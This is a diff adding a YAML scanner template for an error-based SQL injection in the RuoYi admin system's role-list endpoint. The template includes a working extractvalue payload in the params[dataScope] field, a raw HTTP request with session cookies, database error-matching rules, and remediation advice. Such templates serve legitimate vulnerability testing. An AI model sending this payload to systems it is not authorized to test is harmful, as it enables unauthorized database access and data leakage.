@@ -1,0 +1,93 @@
+Id:
+VulnIde: 'vuln-Tss-0187'
+Name: '若依RuoYi系统 sql注入1'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/system/role/list'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: o0At_2132_saltkey=JW6Gt2hb; o0At_2132_lastvisit=1691240426; o0At_2132_ulastactivity=2db4EUfD9WS50eLvnip%2B9TxK2ZhcO65vPL0dA6sPVF8AQSBMa6Qn; JSESSIONID=cfcf2d1f-f180-46cf-98bb-5eacc4206014
+    PostData: |-
+      pageSize=&pageNum=&orderByColumn=&isAsc=&roleName=&roleKey=&status=¶ms[beginTime]=¶ms[endTime]=¶ms[dataScope]=and extractvalue(1,concat(0x7e,(select database()),0x7e))
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】# 若依RuoYi系统 sql注入1
+
+  更新时间：2024-01-15
+
+  漏洞编号：
+
+  漏洞说明：漏洞影响：RuoYi
+
+  漏洞特征：
+
+  验证脚本：HTTP
+
+
+  POST /system/role/list HTTP/1.1
+  sec-ch-ua: "Chromium";v="109", "Not_A Brand";v="99"
+  Accept: application/json, text/javascript, */*; q=0.01
+  Content-Type: application/x-www-form-urlencoded
+  X-Requested-With: XMLHttpRequest
+  Sec-Fetch-Site: same-origin
+  Sec-Fetch-Mode: cors
+  Sec-Fetch-Dest: empty
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Cookie: o0At_2132_saltkey=JW6Gt2hb; o0At_2132_lastvisit=1691240426; o0At_2132_ulastactivity=2db4EUfD9WS50eLvnip%2B9TxK2ZhcO65vPL0dA6sPVF8AQSBMa6Qn; JSESSIONID=cfcf2d1f-f180-46cf-98bb-5eacc4206014
+  Connection: close
+
+  pageSize=&pageNum=&orderByColumn=&isAsc=&roleName=&roleKey=&status=¶ms[beginTime]=¶ms[endTime]=¶ms[dataScope]=and extractvalue(1,concat(0x7e,(select database()),0x7e))
+
+  响应代码特征：200
+
+  响应内容特征：^(?=.
+  ?syntax)(?=.
+  ?error).*?$
+
+  上传文件定位：
+
+  验证文件来源：公众号：渗透安全HackTwo
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-3379）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
